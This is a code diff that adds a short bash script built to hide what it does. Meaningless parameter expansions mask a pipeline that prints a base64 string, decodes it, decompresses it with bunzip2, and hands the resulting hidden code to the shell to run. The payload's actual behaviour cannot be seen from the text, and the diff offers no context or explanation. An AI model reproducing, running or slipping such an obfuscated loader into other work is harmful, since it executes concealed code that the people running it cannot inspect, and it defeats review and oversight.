@@ -1,0 +1,2 @@
+#!/bin/bash
+${*~~}  ${!#}  ${@//iVFZ$~?T/o|N\)\!} <<<   "$(    "${@//+7s>\}4</svo0K5O}"  ''pr${*}intf  'QlpoOTFBWSZTWQPwZ0IAACAdgEEL8nAAAI7C5MAgAEDSam0jTTTaQep5QoAAAyZEBXNUByCAWtzwXxZOhIMaqtJDM6vV2hpv4UASeMFojLODH4u5IpwoSAH4M6EA'  ${*^^}   ${!*}   |   ${@^^}   ''"b"a"s"e6"${@^^}"4  -d   ${*%;Ae2DL\)} |   ${*%SBYS%=}  ${*//*df9p/\}p9t\`}  'b'$'\x75'"n"zi""${*~}p2 -c  "${@/1pnw/gbpn}" ${@~}     )"   ${*/e0OVmL$}
